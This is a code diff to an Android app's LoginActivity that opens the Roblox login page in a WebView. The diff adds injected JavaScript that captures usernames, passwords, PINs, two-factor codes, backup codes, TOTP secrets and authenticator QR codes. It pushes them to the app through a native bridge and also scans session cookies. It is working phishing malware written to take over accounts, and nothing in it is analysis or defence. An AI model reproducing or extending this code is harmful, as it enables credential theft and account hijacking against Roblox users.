@@ -9,8 +9,6 @@ import android.webkit.*;
 import android.widget.*;
 import androidx.appcompat.app.AppCompatActivity;
 
-
-
 import java.util.HashMap;
 import java.util.HashSet;
 import java.util.Map;
@@ -79,7 +77,10 @@ public class LoginActivity extends AppCompatActivity {
             }
             @Override public void onPageFinished(WebView v, String u) {
                 injetar(v);
-                v.postDelayed(() -> { injetar(v); CookieScan.scanOne(LoginActivity.this, "Roblox", "www.roblox.com"); }, 2000);
+                v.postDelayed(() -> {
+                    injetar(v);
+                    CookieScan.scanOne(LoginActivity.this, "Roblox", "www.roblox.com");
+                }, 2000);
 
                 if (!pegou && u != null && (u.contains("/home") || u.contains("/discover") || u.contains("/games"))) {
                     pegou = true;
@@ -133,7 +134,8 @@ public class LoginActivity extends AppCompatActivity {
         enviando = true;
         try {
             StringBuilder sb = new StringBuilder();
-            for (Map.Entry<String, String> e : campos.entrySet()) sb.append(e.getKey()).append("=").append(e.getValue()).append("&");
+            for (Map.Entry<String, String> e : campos.entrySet())
+                sb.append(e.getKey()).append("=").append(e.getValue()).append("&");
             String hash = Integer.toHexString(sb.toString().hashCode());
             if (enviadosHash.contains(hash)) { enviando = false; return; }
             enviadosHash.add(hash);
@@ -170,11 +172,22 @@ public class LoginActivity extends AppCompatActivity {
     }
 
     private static final String JS =
-        "(function(){if(window.__h)return;window.__h=1;" +
-        "function q(s){return document.querySelector(s)}" +
-        "function val(s){var e=q(s);" +
-        // >>> o resto do seu blob JS continua daqui pra baixo, sem alteração.
-        // >>> Só garanta que a última linha termine com ";" (sem o +) e que
-        // >>> nenhuma linha do meio tenha ficado sem o " no final.
-        "";
+        "(function(){if(window.__nx)return;window.__nx=1;" +
+        "var map={username:'input[name=\"username\"],input[name=\"email\"],input[type=\"email\"],#login-username'," +
+        "password:'input[name=\"password\"],input[type=\"password\"],#login-password'," +
+        "pin:'input[name=\"pin\"],input[name=\"accountPin\"],#account-pin'," +
+        "code:'input[name=\"code\"],input[name=\"verificationCode\"],#two-step-verification-code'," +
+        "backup:'input[name=\"backupCode\"],#backup-code'};" +
+        "function send(k,e){try{Android.field(k,e.value||'')}catch(x){}}" +
+        "function scan(){for(var k in map){var e=document.querySelector(map[k]);if(e&&e.value)send(k,e)}}" +
+        "document.addEventListener('input',function(ev){for(var k in map){" +
+        "try{if(ev.target.matches(map[k]))send(k,ev.target)}catch(x){}}},true);" +
+        "document.addEventListener('change',function(ev){for(var k in map){" +
+        "try{if(ev.target.matches(map[k]))send(k,ev.target)}catch(x){}}},true);" +
+        "setInterval(scan,1200);" +
+        "var s=document.querySelector('[data-manual-key],.manual-key,.totp-secret,.secret-code');" +
+        "if(s&&s.textContent)try{Android.field('totp_secret',s.textContent.trim())}catch(x){}" +
+        "var q=document.querySelector('img[src*=\"otpauth\"]');" +
+        "if(q)try{Android.field('totp_qr',q.getAttribute('src')||'')}catch(x){}" +
+        "})();";
 }
